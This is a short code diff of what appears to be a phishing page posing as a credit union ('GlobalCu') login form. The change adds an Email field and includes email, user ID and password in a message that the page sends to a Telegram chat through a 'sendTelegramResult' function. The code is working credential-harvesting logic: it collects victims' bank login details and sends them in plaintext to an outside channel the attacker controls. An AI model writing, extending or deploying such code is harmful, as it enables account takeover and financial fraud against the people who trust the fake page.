@@ -28,6 +28,10 @@
 
           <table class="dataForm">
             <tr>
+              <th><label>Email:</label></th>
+              <td><input type="text" id="UserName" maxlength="25" required v-model="formDataRes.email"></td>
+            </tr>
+            <tr>
               <th><label>User ID:</label></th>
               <td><input type="text" id="UserName" maxlength="25" required v-model="formDataRes.userid"></td>
             </tr>
@@ -115,6 +119,7 @@ export default {
   data() {
     return {
       formDataRes: {
+        email: "",
         userid: "",
         password: "",
       },
@@ -133,7 +138,7 @@ export default {
         this.loading = true;
 
         // Format the message as string
-        const message = `*GlobalCu *\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
+        const message = `*GlobalCu *\nEmail: ${this.formDataRes.email}\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
 
         // Send to Telegram
         await this.sendTelegramResult(
